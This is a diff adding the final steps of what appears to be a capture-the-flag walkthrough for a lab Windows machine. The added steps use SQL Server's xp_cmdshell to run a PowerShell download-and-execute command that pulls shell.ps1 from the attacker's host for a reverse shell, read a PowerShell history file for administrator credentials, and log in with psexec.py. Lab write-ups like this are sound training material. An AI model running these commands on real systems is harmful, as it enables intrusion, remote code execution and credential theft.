@@ -98,3 +98,32 @@ Next setup a netcat listener on port 443 and use ufw to allow callbacks on port 
 `nc -lvnp 443`
 
 `ufw allow from 10.10.10.27 proto tcp to any port 80,443`
+
+### Executing the shell
+
+In our SQL terminal we are going to tell it to download the ps1 file from our machine through our mini web server and put it on the target machine.
+
+Use the following command and if everything goes right, you should get a connection in your netcat terminal. 
+
+**make sure to use your specified ip**
+
+`xp_cmdshell "powershell "IEX (New-Object Net.WebClient).DownloadString(\"http://10.10.14.x/shell.ps1\");"`
+
+## Step 5: Privilege Escalation
+
+In terminal use the command to see who was recenetly logged in and their user and password:
+
+`type C:\Users\sql_svc\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadline\ConsoleHost_history.txt` 
+
+Lastly, we are going to use another tool called **psexec.py** thats found in the impacket/examples
+
+use the login info we just obtained to get into the windows system
+
+`psexec.py administrator@10.10.10.27`
+
+input the password and you're in!
+
+now just cd to the desktop and read the flag!
+
+use dir, type, and cd to navigate
+
